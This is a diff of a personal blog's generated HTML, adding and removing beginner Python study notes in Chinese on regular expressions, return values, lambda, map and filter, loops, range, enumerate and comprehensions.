+<ul>
+<li><code>m.group()</code> &#x2F; <code>m.group(0)</code>：完整匹配到的全部文本</li>
+<li><code>m.group(1)</code>：第 1 个捕获分组内容，<code>group(2)</code> 第二个分组</li>
+<li><code>m.start()</code>：匹配片段起始下标</li>
+<li><code>m.end()</code>：匹配片段结束下标</li>
+<li><code>m.span()</code>：返回 <code>(start, end)</code> 元组</li>
+</ul>
+<p>典型场景：</p>
+<p>适合：只想确认 “有没有”、提取<strong>第一个符合条件</strong>的片段，同时需要拿到分组、位置信息。</p>
+<p>re.sub 的作用：用正则找到匹配内容，替换成别的内容<br>语法：re.sub(pattern, repl, string, count&#x3D;0, flags&#x3D;0)<br>• pattern：正则模板<br>• repl：替换后的内容（可以是字符串，也可以是函数）<br>• string：原始文本<br>• count：最多替换多少次，默认 0 &#x3D; 全部替换<br>• flags：修饰符</p>
+<p>例子一：把所有匹配到的内容换成固定字符串。</p>
+<p>import re</p>
+<p>s &#x3D; “苹果 香蕉 苹果 橙子”<br>res &#x3D; re.sub(r”苹果”, “西瓜”, s)<br>print(res)<br>输出：<br>西瓜 香蕉 西瓜 橙子</p>
+<p>例子二：一次性把多个符号都换成同一个东西。 例：把逗号、分号全部换成空格</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">s = &quot;a,b;c,d&quot;</span><br><span class="line">res = re.sub(r&quot;[,;]&quot;, &quot; &quot;, s)</span><br><span class="line">print(res)</span><br></pre></td></tr></table></figure>
+
+<p>输出：</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br></pre></td><td class="code"><pre><span class="line">a b c d</span><br></pre></td></tr></table></figure>
+
+
+
+<p>例子三：调换日期顺序</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">s = &quot;2026-12-04&quot;</span><br><span class="line">res = re.sub(r&quot;(\d&#123;4&#125;)-(\d&#123;2&#125;)-(\d&#123;2&#125;)&quot;, r&quot;\2/\3/\1&quot;, s)</span><br><span class="line">print(res)</span><br></pre></td></tr></table></figure>
+
+<p>先看正则里三个分组：</p>
+<ul>
+<li><code>(\d&#123;4&#125;)</code> → 分组 1：<code>2026</code>（年）</li>
+<li><code>(\d&#123;2&#125;)</code> → 分组 2：<code>12</code>（月）</li>
+<li><code>(\d&#123;2&#125;)</code> → 分组 3：<code>04</code>（日）</li>
+</ul>
+<p>替换模板：<code>r&quot;\2/\3/\1&quot;</code></p>
+<ul>
+<li><code>\2</code> → 月</li>
+<li><code>\3</code> → 日</li>
+<li><code>\1</code> → 年</li>
+</ul>
+<p>拼在一起就是：<code>12/04/2026</code>。</p>
+<p>相当于把抓到的几段内容，<strong>重新排列顺序</strong>。</p>
+<p>注意：在很多场景下 <code>\1</code> 会被 Python 字符串提前解析，不一定能正常传给正则替换引擎。 两边都加上 <code>r&quot;&quot;</code>，反斜杠原样保留，交给 <code>re.sub</code> 识别成分组引用，更稳妥</p>
+<ul>
+<li><code>re.search</code>：<strong>任意位置，找到第一个就停</strong></li>
+<li><code>re.match</code>：只从字符串最开头匹配，开头不满足直接 <code>None</code></li>
+<li><code>re.findall</code>：全文全部匹配，返回列表，不返回 Match 对象</li>
+</ul>
+<p><code>search</code> 返回 Match 对象，<code>findall</code> 返回列表，行为不一样</p>
+<img src="/2026/12/03/计算机网络学习笔记-第九章/image-20261203093342319.png" alt="image-20261203093342319" style="zoom:50%;" />
+
+
+
+
+
+<img src="/2026/12/03/计算机网络学习笔记-第九章/image-20261203091636111.png" alt="image-20261203091636111" style="zoom:25%;" />
+
+
+
+
+
+
+
+<p>两种写法结果一样但是第二种明显更简洁</p>
+<img src="/2026/12/03/计算机网络学习笔记-第九章/image-20261203092016505.png" alt="image-20261203092016505" style="zoom:25%;" />
+
+<p>空格也在&#x2F;D里面所以yuan空格后遇到数字再停下</p>
+<img src="/2026/12/03/计算机网络学习笔记-第九章/image-20261203092447846.png" alt="image-20261203092447846" style="zoom:25%;" />
+
+<p>出现两个cat，但是我们只想要完整单词cat所以就要用&#x2F;b</p>
+<img src="/2026/12/03/计算机网络学习笔记-第九章/image-20261203092913772.png" alt="image-20261203092913772" style="zoom:25%;" />
+
+<p>他把边界是数字字母的淘汰，但是它包含空格</p>
+<img src="/2026/12/03/计算机网络学习笔记-第九章/image-20261203093130590.png" alt="image-20261203093130590" style="zoom:25%;" />
+
+<p>前后都加边界</p>
+<p>练习;</p>
+<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">text = &quot;hi hihi, hi!&quot;</span><br><span class="line">res = re.findall(r&quot;\bhi\b&quot;, text)</span><br><span class="line">print(res) # [&#x27;hi&#x27;, &#x27;hi&#x27;]</span><br></pre></td></tr></table></figure>
+      
+    </div>
+    <footer class="article-footer">
+      <a data-url="https://wangxinyi137.github.io/2026/12/03/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%B9%9D%E7%AB%A0/" data-id="cmxerdar7000kj08f358q26ps" data-title="计算机网络学习笔记-第九章" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      
+      
+      
+    </footer>
+  </div>
+  
+</article>
+
+
+
+  
     <article id="post-计算机网络学习笔记-第7章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
   <div class="article-meta">
     <a href="/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/" class="article-date">
@@ -94,14 +1256,21 @@
     <div class="e-content article-entry" itemprop="articleBody">
       
         <p>1.定义函数时return后的不执行</p>
-<p>2.retun相关例题</p>
+<p>2.学习return        </p>
+<p>  def add(a, b):    </p>
+<p>​                        res &#x3D; a + b</p>
+<p>​                        print(res)</p>
+<p>s &#x3D; add(3,5）  #调用add函数</p>
+<p>print(s) </p>
+<p> 输出：8 None</p>
+<p>​      第二个print输出，因为没有return res把里面算好的 8 拿出去交给 s所以输出为none,没有 return 把 res 送出函数,Python 规定：函数如果没有写 return，默认返回 None</p>
 <p><img src="/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-11-28-154744.png" alt="屏幕截图 2026-11-28 154744"></p>
 <p><img src="/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-11-28-154915-1795852578418.png" alt="屏幕截图 2026-11-28 154915"></p>
 <p>3.局部变量与全局变量</p>
 <p><img src="/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-11-28-160612-1795853338369.png" alt="屏幕截图 2026-11-28 160612"></p>
-<p>4.globe关键字</p>
+<p>4.global关键字</p>
 <p><img src="/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-11-28-161353.png" alt="屏幕截图 2026-11-28 161353"></p>
-<p>6.lambda匿名函数：</p>
+<p>6.lambda匿名函数：<code>lambda</code> 用来创建<strong>简单的、一次性的匿名函数</strong>，不用写 <code>def</code>、不用起函数名</p>
 <ol>
 <li></li>
 </ol>
@@ -114,19 +1283,24 @@
 <p>a.例子：题目：列表 data &#x3D; [3,6,8,11,15,20] 要求：先用 filter 筛选大于 10 的数字，再用 map 把它们乘 2，最后用 reduce 求和。</p>
 <p>答案：</p>
 <p><img src="/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-11-28-172403.png" alt="屏幕截图 2026-11-28 172403"></p>
-<p>b.<code>map(...)</code> 运行之后会产生一个迭代器对象</p>
+<p>b.<code>map(...)</code>：把一个函数，依次作用到可迭代对象（列表、元组、range 等）的每一个元素上，返回一个 map 迭代器</p>
+<p> 运行之后会产生一个迭代器对象</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br></pre></td><td class="code"><pre><span class="line">nums = [1,2,3,4,5,6]</span><br><span class="line">res = filter(lambda x: x % 2 == 0, nums)</span><br><span class="line">print(list(res)) # [2,4,6]赛选偶数</span><br></pre></td></tr></table></figure>
 
 <p>或numbers &#x3D; [1, 2, 3, 4, 5]<br>squared &#x3D; list(map(lambda x: x**2, numbers))<br>print(squared)  # 输出: [1, 4, 9, 16, 25]</p>
 <p><code>list()</code> 的作用：<strong>把可迭代对象解开，变成我们熟悉的列表，方便查看、取值</strong></p>
-<p>7.python中列表的修改方法：</p>
+<p>c.</p>
+<p>1.可迭代对象（iterable）：能被 for 循环遍历的东西，比如 list、tuple、str、set。<br>◦ 特点：自带 iter() 方法；可以反复遍历，列表你遍历多少次都还在。</p>
+<ol start="2">
+<li>迭代器（iterator）：从可迭代对象里生成出来、负责取值的工具。<br>◦ 必须同时具备两个方法：<br>◦ iter()：返回自己<br>◦ next()：取出下一个元素，没有元素时抛出 StopIteration 异常<br>口诀：所有迭代器都是可迭代对象，但可迭代对象不一定是迭代器<br>列表是可迭代对象，但它本身不是迭代器。）hon中列表的修改方法：</li>
+</ol>
 <p><img src="/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/%E5%B1%8F%E5%B9%95%E6%88%AA%E5%9B%BE-2026-11-28-202353.png" alt="屏幕截图 2026-11-28 202353"></p>
 <p>注意以上所有没有输出</p>
 
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/" data-id="cmx3cy1xj00010k8f7com5euw" data-title="计算机网络学习笔记-第7章" class="article-share-link"><span class="fa fa-share">分享</span></a>
+      <a data-url="https://wangxinyi137.github.io/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC7%E7%AB%A0/" data-id="cmxerdar20005j08fbg1z77ut" data-title="计算机网络学习笔记-第7章" class="article-share-link"><span class="fa fa-share">分享</span></a>
       
       
       
@@ -185,12 +1359,8 @@
 <p>答案：（注意input里的描述，if和print的缩进）</p>
 <figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line">is_vip = int(input(&quot;是否会员（1是，0不是）：&quot;))</span><br><span class="line">money = float(input(&quot;请输入消费金额：&quot;))</span><br><span class="line"></span><br><span class="line">if is_vip == 1:</span><br><span class="line">    if money &gt;= 1000:</span><br><span class="line">        print(&quot;VIP大客户&quot;)</span><br><span class="line">    elif money &gt;= 500:</span><br><span class="line">        print(&quot;VIP普通客户&quot;)</span><br><span class="line">    else:</span><br><span class="line">        print(&quot;VIP小额客户&quot;)</span><br><span class="line">else:</span><br><span class="line">    if money &gt;= 1000:</span><br><span class="line">        print(&quot;非会员大客户&quot;)</span><br><span class="line">    else:</span><br><span class="line">        print(&quot;普通散客&quot;)</span><br></pre></td></tr></table></figure>
 
-<p>7.学习return</p>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br></pre></td><td class="code"><pre><span class="line">def add(a, b):</span><br><span class="line">    res = a + b</span><br><span class="line">    print(res)</span><br><span class="line"></span><br><span class="line">s = add(3,5)</span><br><span class="line">print(s)</span><br></pre></td></tr></table></figure>
 
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br></pre></td><td class="code"><pre><span class="line">8</span><br><span class="line">None</span><br></pre></td></tr></table></figure>
 
-<p>第二个print输出，因为没有return res把里面算好的 8 拿出去交给 s所以输出为none,没有 return 把 res 送出函数,Python 规定：函数如果没有写 return，默认返回 None</p>
 <p>8.可更改对象与不可更改对象</p>
 <p>不可变类型：变量赋值 a&#x3D;5 后再赋值 a&#x3D;10，这里实际是新生成一个 int 值对象 10，再让 a 指向它，而 5 被丢弃，不是改变 a 的值，相当于新生成了 a。<br>可变类型：变量赋值 la&#x3D;[1,2,3,4] 后再赋值 la[2]&#x3D;5 则是将 list la 的第三个元素值更改，本身la没有动，只是其内部的一部分值被修改了。</p>
 <p>8.了解函数</p>
@@ -204,986 +1374,7 @@
       
     </div>
     <footer class="article-footer">
-      <a data-url="https://wangxinyi137.github.io/2026/11/28/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC6%E7%AB%A0/" data-id="cmx3cy1xg00000k8ffndw3xg1" data-title="计算机网络学习笔记-第6章" class="article-share-link"><span class="fa fa-share">分享</span></a>
-      
-      
-      
-    </footer>
-  </div>
-  
-</article>
-
-
-
-  
-    <article id="post-计算机网络学习笔记-第五章" class="h-entry article article-type-post" itemprop="blogPost" itemscope itemtype="https://schema.org/BlogPosting">
-  <div class="article-meta">
-    <a href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%94%E7%AB%A0/" class="article-date">
-  <time class="dt-published" datetime="2026-11-27T01:54:25.000Z" itemprop="datePublished">2026-11-27</time>
-</a>
-    
-  </div>
-  <div class="article-inner">
-    
-    
-      <header class="article-header">
-        
-  
-    <h1 itemprop="name">
-      <a class="p-name article-title" href="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%94%E7%AB%A0/">计算机网络学习笔记-第五章</a>
-    </h1>
-  
-
-      </header>
-    
-    <div class="e-content article-entry" itemprop="articleBody">
-      
-        <p>1.while 语句时还有另外两个重要的命令 continue，break 来跳过循环，continue 用于跳过该次循环，break 则是用于退出循环，此外”判断条件”还可以是个常值，表示循环必定成立，具体用法如下：</p>
-<h1 id=""><a href="#" class="headerlink" title=""></a></h1><p>a.例子：</p>
-<p>i &#x3D; 1<br>while i &lt; 10:<br>    i +&#x3D; 1<br>    if i%2 &gt; 0:     # 非双数时跳过输出<br>        continue<br>   (if not)print i         # 输出双数2、4、6、8、10</p>
-<p>i &#x3D; 1<br>while 1:            # 循环条件为1必定成立<br>    print i         # 输出1~10<br>    i +&#x3D; 1<br>    if i &gt; 10:     # 当i大于10时跳出循环<br>        break</p>
-<p>2.为什么最后一个前不加循环的条件 count &lt; 9<br>count &#x3D; 0<br>while (count &lt; 9):<br>    print ‘The count is:’,<br> count<br>    count<br>&#x3D; count + 1<br>print “Good bye!”<br>￼</p>
-<p>疑惑：为什么最后一个前不加循环的条件 count &lt; 9</p>
-<p>答案：￼while 只写进入循环的条件 count &lt; 9，不需要单独写 count &gt;&#x3D;9 的判断！<br>循环规则：<br>while 条件:<br>✅ 条件为 True → 进入循环执行循环体<br>❌ 条件为 False → 直接退出循环，while 是循环反复判断：每一轮循环结束，都回头重新判断一次条件。<br>￼扩展：和 break 写法对比<br>如果用 break，就需要在循环里面写 if count &gt;&#x3D;9: break：</p>
-<p>count &#x3D; 0<br>while True:   # 永远为真的循环<br> print(‘The count is:’, count)<br> count<br>&#x3D; count + 1<br> if count &gt;&#x3D;9:<br>     break<br>print(“Good bye!”)<br>￼<br>两种写法区别：</p>
-<p>a.普通 while：在 while 行写继续循环的条件，条件失效自动退出（现在这个例子）</p>
-<p>b.while True + break：无限循环，在内部 if 判断满足退出条件，手动 break 跳出</p>
-<p>3.无限循环<br>如果条件判断语句永远为 true，循环将会无限的执行下去，如下实例：</p>
-<p>var &#x3D; 1<br>while var &#x3D;&#x3D; 1 :  # 该条件永远为true，循环将无限执行下去<br>   num &#x3D; raw_input(“Enter a number  :”)<br>   print “You entered: “, num</p>
-<p>print “Good bye!”<br>以上实例输出结果：<br>Enter a number  :20<br>You entered:  20<br>Enter a number  :29<br>You entered:  29</p>
-<p>注意：以上的无限循环你可以使用 CTRL+C 来中断循环。</p>
-<p>4.flag &#x3D; 1<br>while (flag): print ‘Given flag is really true!’<br>print “Good bye!”<br>￼思考：</p>
-<ol>
-<li>在 Python 里，非 0 数字代表布尔真，flag &#x3D; 1 → 条件恒成立。</li>
-<li>while(flag) 条件永远为 True，会无限循环执行 print。</li>
-<li>下面那句 print “Good bye!” 永远没有机会执行到。<br>✅ 输出结果：<br>无限不停地打印：<br>￼<br>￼<br>Given flag is really true!<br>Given flag is really true!<br>Given flag is really true!<br>……（无限刷屏）<br>￼<br>终止方式：按下 Ctrl + C 中断程序。</li>
-</ol>
-<p>5.Python 中用 elif 代替了 else if，所以if语句的关键字为：if – elif – else。<br>注意：<br>a、每个条件后面要使用冒号 :，表示接下来是满足条件后要执行的语句块。<br>b、使用缩进来划分语句块，相同缩进数的语句在一起组成一个语句块。<br>￼</p>
-<p>6.enumerate() 详解<br>a.   enumerate 是 Python 内置函数，作用：遍历序列，同时拿到 索引 + 元素值<br>语法：<br>￼enumerate(可迭代对象, start&#x3D;0)<br>￼<br>• start：索引从几开始，默认 0<br>基础写法：<br>lst &#x3D; [“苹果”, “香蕉”, “橙子”]</p>
-<p>for i, v in enumerate(lst):<br>    print(i, v)<br>￼<br>输出：<br>0 苹果<br>1 香蕉<br>2 橙子<br>￼<br>• i → 索引<br>• v → 当前元素</p>
-<p>b.   和普通 for 对比<br>普通写法（要自己维护下标，麻烦）：<br>lst &#x3D; [“a”,”b”,”c”]<br>i &#x3D; 0<br>for v in lst:<br>    print(i, v)<br>    i +&#x3D; 1<br>￼<br>enumerate 就是帮你自动做这个下标计数。<br>常见场景</p>
-<ol>
-<li><p>需要知道元素在第几个位置</p>
-</li>
-<li><p>需要同时打印序号 + 元素<br>￼</p>
-<p>c.      小坑提醒<br>• 字典不能直接 enumerate，如果要遍历字典：<br>d &#x3D; {“a”:1,”b”:2}<br>for i, (k, v) in enumerate(d.items()):<br> print(i, k, v)<br>￼<br>0 a 1<br>1 b 2</p>
-</li>
-</ol>
-<p>7.range () 详解<br>1.range 是 Python 内置函数，用来生成一串连续的整数序列，经常搭配 for 循环使用。<br>三种写法</p>
-<p>a.   range (结束值) → 从 0 开始，到【结束值 - 1】<br>for i in range(5):<br> print(i)<br>￼<br>输出：<br>0<br>1<br>2<br>3<br>4<br>￼<br>✅ 规则：range(n) → 0,1,2,…,n-1，不包含 n</p>
-<p>b.    range (起始值，结束值)<br>for i in range(2,6):<br> print(i)<br>￼<br>输出：<br>2<br>3<br>4<br>5<br>￼<br>从 2 开始，到 5 停止，不包含 6</p>
-<p>c.     range (起始值，结束值，步长)<br>注：步长 &#x3D; 每次加多少<br>for i in range(1,10,2):<br> print(i)<br>￼<br>输出：</p>
-<p>1<br>3<br>5<br>7<br>9<br>￼<br>每次 +2，到小于 10 为止<br>步长也可以写负数（倒着数）：<br>for i in range(5,0,-1):<br> print(i)<br>￼<br>输出：<br>5<br>4<br>3<br>2<br>1<br>￼</p>
-<ol start="8">
-<li>range 和 enumerate 的对比</li>
-</ol>
-<p>   • range：只拿数字，一般用来当索引</p>
-<p>   lst &#x3D; [10,20,30]<br>   for i in range(len(lst)):<br>    print(i, lst[i])</p>
-<p>   注释：len(lst) → 列表长度：3</p>
-<ol start="2">
-<li>range(3) → 生成 0, 1, 2，i 依次取这三个值</li>
-<li>lst[i]：按索引取列表元素</li>
-</ol>
-<p>   • enumerate：直接同时拿到 索引 i 和 值 v，更方便<br>   lst &#x3D; [10,20  ,30]<br>   for i, v in enumerate(lst):<br>    print(i, v)<br>   ￼<br>   坑点：</p>
-<ol>
-<li>一定记住：左闭右开，取不到结束数字<br> range(1,5) 只有 1,2,3,4，没有 5</li>
-<li>range 只能放整数，不能写小数</li>
-<li>想要把 range 转成列表：list(range(1,5)) → [1,2,3,4]</li>
-</ol>
-<p>9.斐波那契数：</p>
-<p>可控次数: </p>
-<p>  1.a,  b &#x3D; 0, 1<br>    while b &lt; 10:<br>    print(b)<br>    a, b &#x3D; b, a + b</p>
-<ol start="2">
-<li></li>
-</ol>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br></pre></td><td class="code"><pre><span class="line">a, b = 0, 1</span><br><span class="line">n = 15</span><br><span class="line">for i in range(n):</span><br><span class="line">    print(a)</span><br><span class="line">    a, b = b, a + b</span><br></pre></td></tr></table></figure>
-
-<p>无限循环：</p>
-<ol start="3">
-<li></li>
-</ol>
-<figure class="highlight plaintext"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br></pre></td><td class="code"><pre><span class="line">a, b = 0, 1</span><br><span class="line">while True:</span><br><span class="line">    print(a)</span><br><span class="line">    a, b = b, a + b   # 同时更新：新a=旧b，新b=旧a+旧b</span><br></pre></td></tr></table></figure>
-
-<p>￼注意要加循环不加就不能循环<br>斐波那契数列规则：后一个数 &#x3D; 前面两个数相加<br>数列：1, 1, 2, 3, 5, 8, 13…</p>
-<ol start="10">
-<li>Python 运算优先级（从高到低，越上面越先算）<br>口诀：括号 &gt; 幂运算 &gt; 正负号 &gt; 乘除取余 &gt; 加减 &gt; 比较 &gt; 逻辑 not &gt; and &gt; or<br>优先级运算符</li>
-</ol>
-<pre><code>1.（最高）:()
-括号，括号里面优先算，可以改变顺序
-2.**
-幂运算（次方），2**3 就是 2 的 3 次方
-
-3.  +x、-x
-   正号、负号（一元运算符)
-4. *、/、//、%
-   乘、除、地板除、取余
-   5.+、-
-   加法、减法
-   6.&lt;、&lt;=、&gt;、&gt;=、==、!=
-   比较运算，结果是 True / False
-   7.not
-   逻辑非
-   8.and
-   逻辑与
-   9.（最低）or
-   逻辑或
-   ✅ 同优先级：大部分从左往右算
-   唯一例外：幂运算 ** 是从右往左算
-   2 ** 3 ** 2   # 等价 2 ** (3**2) → 2**9=512，不是 (2**3)**2
-   ￼
-   ￼逻辑混合
-   1&gt;0 and 2&lt;0 or 3&gt;1
-   ￼
-   优先级：and 高于 or
-   先算 1&gt;0 and 2&lt;0 → True and False → False
-   再算 False or 3&gt;1 → False or True → True
-</code></pre>
-<ol start="11">
-<li></li>
-</ol>
-<p><img src="/2026/11/27/%E8%AE%A1%E7%AE%97%E6%9C%BA%E7%BD%91%E7%BB%9C%E5%AD%A6%E4%B9%A0%E7%AC%94%E8%AE%B0-%E7%AC%AC%E4%BA%94%E7%AB%A0/image-20261127130451691.png" alt="image-20261127130451691"></p>
-<p>lst &#x3D; [‘Google’, ‘Runoob’, ‘Zhihu’, ‘Taobao’, ‘Wiki’]<br>第一句：print(“list[1]: “, list[1])<br>list[1] 取正数索引 1的元素<br>输出：Runoob<br>第二句切片：list[1:-2]<br>切片通用格式：lst[start : end]<br>✅ 规则：包含 start，不包含 end（左闭右开）<br>• start &#x3D; 1：从索引 1（Runoob）开始，取它<br>• end &#x3D; -2：-2 对应 Taobao，到这里停止，不取 Taobao</p>
-<p>切片补充要点</p>
-<ol>
-<li><p>切片里可以正数、负数混合写</p>
-</li>
-<li><p>[a:b] 永远记住：取到 b 对应的位置之前，b 本身不要</p>
-</li>
-<li></li>
-</ol>
-<p>a.  Python 布尔 bool<br>布尔类型只有两个值：<br>True    # 真，本质等价数字 1<br>False   # 假，本质等价数字 0<br>￼<br>类型：type(True) → &lt;class ‘bool’&gt;<br>bool 是 int 的子类！isinstance(True, int) 结果是 True<br>一、核心考点 1：哪些东西是假（False）【必考！】<br>假值（在 if、while 条件里自动当成 False）:<br>0、0.0、0j<br>“” 空字符串<br>[] 空列表<br>{} 空字典<br>() 空元组<br>set() 空集合<br>None<br>￼<br>其余所有值，全部默认为 True<br>if “0”:    # 非空字符串，True<br>if [0]:    # 列表不为空，True<br>￼<br>✅ 速记：空、0、None 为假；剩下全是真<br>b.</p>
-<p>布尔运算（逻辑运算符优先级：not &gt; and &gt; or）<br>• not 非：取反<br>not True   # False<br>not 0      # True<br>￼<br>• and 与：两边都真才是真；短路特性<br>左边为 False，直接返回左边，不执行右边<br>• or 或：一边真就为真；短路特性<br>左边为 True，直接返回左边，不执行右边<br>✨ 重要考点：and &#x2F;or 不一定返回 True&#x2F;False，返回最后求值的那个值<br>3 and 4   # 4<br>0 and 4   # 0<br>3 or 0    # 3<br>0 or None # None<br>￼<br>c.</p>
-<p>比较运算符，结果是布尔<br>1 &lt; 2       # True<br>2 &#x3D;&#x3D; 3      # False<br>2 !&#x3D; 3      # True<br>￼</p>
-<ol start="13">
-<li></li>
-</ol>
-<p>Python 推导式大全<br>一句话：推导式 &#x3D; 简洁写法，用一行循环生成容器<br>四种：列表、字典、集合、元组（注意元组推导式特殊！）<br>通用模板：<br>容器 &#x3D; [表达式 for 变量 in 可迭代对象 if 条件]<br>￼<br>if 条件 是可选的，用来过滤<br>￼</p>
-<ol>
-<li>列表推导式 [ ] ✅ 最常用<br>格式：<br>[表达式 for 变量 in 迭代对象 if 条件]<br>￼<br>示例 1：生成 0~9 的平方<br>lst &#x3D; [i*i for i in range(10)]<br>print(lst)</li>
-</ol>
-<p>[0, 1, 4, 9, 16, 25, 36, 49, 64, 81]</p>
-<p>￼<br>等价普通 for：<br>lst &#x3D; []<br>for i in range(10):<br> lst.append(i*i)</p>
-<p>示例 2：加 if 过滤，只保留偶数<br>lst &#x3D; [i for i in range(10) if i % 2 &#x3D;&#x3D; 0]<br>print(lst) # [0,2,4,6,8]<br>￼<br>示例 3：双循环（嵌套）</p>
-<p>res &#x3D; [f”{x}-{y}” for x in [1,2] for y in [“a”,”b”]]<br>print(res) # [‘1-a’,’1-b’,’2-a’,’2-b’]<br>￼<br>￼</p>
-<ol start="2">
-<li>字典推导式 {key:value}<br>格式：<br>{key表达式 : value表达式 for 变量 in 迭代对象 if 条件}<br>￼<br>示例 1：数字：平方<br>d &#x3D; {i:i**2 for i in range(5)}<br>print(d)</li>
-</ol>
-<p>{0: 0, 1: 1, 2: 4, 3: 9, 4: 16}</p>
-<p>￼<br>示例 2：键值翻转（经常用）<br>old &#x3D; {“a”:1, “b”:2}<br>new_d &#x3D; {v:k for k,v in old.items()}<br>print(new_d) # {1: ‘a’, 2: ‘b’}<br>补充：￼.items() 方法（字典专属方法）<br>只属于 dict 字典，作用：把字典里每一组 (键key, 值value) 包装成元组，返回一个可迭代对象，专门用来同时遍历键和值。<br>配套一起记：<br>• .keys() → 只拿所有键<br>• .values() → 只拿所有值<br>• .items() → 键 + 值一起拿<br>⚠️ 如果原字典有重复 value，翻转后会丢失数据<br>示例 3：带条件过滤<br>d &#x3D; {i:i*10 for i in range(10) if i&gt;3}<br>print(d) # {4:40,5:50,6:60,7:70,8:80,9:90}<br>￼</p>
-<ol start="3">
-<li>集合推导式 { }<br>集合特点：自动去重、无序<br>格式：<br>{表达式 for 变量 in 迭代对象 if 条件}<br>￼<br>示例：<br>s &#x3D; {i%3 for i in range(10)}<br>print(s) # {0,1,2} 自动去重<br>￼<br>{0, 1, 2}<br>对比列表推导式，只是把 [] 换成 {}<br>lst &#x3D; [1,2,2,3,3,3]<br>res &#x3D; {x for x in lst}<br>print(res) # {1,2,3}<br>￼<br>{1, 2, 3}<br>￼</li>
-<li>元组推导式 ⚠️【重点坑】<br>没有真正的元组推导式！<br>如果你写 (表达式 for …)，得到的不是 tuple，是生成器 generator！<br>g &#x3D; (i for i in range(5))<br>print(g)  # &lt;generator object …&gt; 生成器，不是元组！<br>￼<br>想要得到元组，要套一层 tuple()<br>t &#x3D; tuple(i for i in range(5))<br>print(t) # (0,1,2,3,4)<br>￼<br>区别：<br>• 列表推导式：一次性生成全部数据，占内存<br>• 生成器：不一次性存全部，用到才算，省内存<br>￼</li>
-</ol>
